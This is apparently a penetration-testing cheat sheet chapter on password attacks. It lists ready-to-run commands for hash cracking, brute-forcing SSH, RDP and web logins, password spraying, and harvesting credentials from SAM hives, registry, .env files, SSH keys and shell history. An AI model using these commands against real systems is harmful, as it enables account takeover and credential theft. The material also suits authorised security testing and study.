@@ -1,0 +1,98 @@
+# 13 — Password Attacks & Credential Harvesting
+
+[← Back to index](README.md)
+
+## 13.1 Offline Hash Cracking
+
+```bash
+# Identify hash type
+hash-identifier 'HASH'
+hashid 'HASH'
+
+# hashcat — mode reference
+hashcat -m 0     hashes.txt rockyou.txt   # MD5
+hashcat -m 100   hashes.txt rockyou.txt   # SHA1
+hashcat -m 1000  hashes.txt rockyou.txt   # NTLM
+hashcat -m 1800  hashes.txt rockyou.txt   # SHA-512crypt (Linux)
+hashcat -m 3200  hashes.txt rockyou.txt   # bcrypt
+hashcat -m 5600  hashes.txt rockyou.txt   # NTLMv2
+hashcat -m 13100 hashes.txt rockyou.txt   # Kerberoast TGS
+hashcat -m 18200 hashes.txt rockyou.txt   # AS-REP Roast
+
+# With rules (more effective)
+hashcat -m 1000 hashes.txt rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+# john
+john hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt
+john hashes.txt --format=nt --wordlist=rockyou.txt
+unshadow /etc/passwd /etc/shadow > combined.txt && john combined.txt
+```
+
+## 13.2 Online Brute Force
+
+```bash
+# Hydra
+hydra -l admin -P rockyou.txt http-post-form '/login:username=^USER^&password=^PASS^:Invalid' TARGET
+hydra -l admin -P rockyou.txt TARGET ssh -t 4
+hydra -L users.txt -P rockyou.txt TARGET ftp
+hydra -l admin -P rockyou.txt TARGET rdp
+
+# crackmapexec password spray
+crackmapexec smb TARGET -u users.txt -p passwords.txt --continue-on-success
+crackmapexec smb TARGET -u admin -H NTLM_HASH
+crackmapexec winrm TARGET -u user -p pass
+
+# medusa
+medusa -h TARGET -u admin -P rockyou.txt -M ssh
+```
+
+## 13.3 Credential Hunting — Windows
+
+```powershell
+# Registry passwords
+reg query HKLM /f password /t REG_SZ /s
+reg query HKCU /f password /t REG_SZ /s
+reg query 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon'
+
+# PowerShell history
+type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+
+# Credential Manager
+cmdkey /list
+
+# Unattend.xml (deployment credentials)
+dir /s /b C:\unattend.xml C:\sysprep.xml C:\*unattend*.xml 2>nul
+
+# GPP cpassword in SYSVOL
+findstr /S /I cpassword \\DOMAIN\SYSVOL\*.xml
+gpp-decrypt 'CPASSWORD_VALUE'
+
+# SAM dump (requires SYSTEM)
+reg save HKLM\SAM C:\Temp\SAM
+reg save HKLM\SYSTEM C:\Temp\SYSTEM
+# From Kali: impacket-secretsdump -sam SAM -system SYSTEM LOCAL
+```
+
+## 13.4 Credential Hunting — Linux
+
+```bash
+# Config files with passwords
+grep -r 'password\|passwd\|secret\|key' /var/www/ 2>/dev/null | grep -v '.js\|.css'
+cat /var/www/html/config.php 2>/dev/null
+cat /var/www/html/.env 2>/dev/null
+
+# SSH keys
+find / -name 'id_rsa' -o -name 'id_ed25519' 2>/dev/null
+cat ~/.ssh/id_rsa
+
+# History files
+cat ~/.bash_history
+cat ~/.mysql_history
+
+# Backup files
+find / -name '*.bak' -o -name '*.old' -o -name '*.backup' 2>/dev/null
+```
+
+---
+
+[← Prev: 12 — Windows Privilege Escalation](12-windows-privilege-escalation.md) | [Next: 14 — Active Directory Attacks →](14-active-directory-attacks.md)
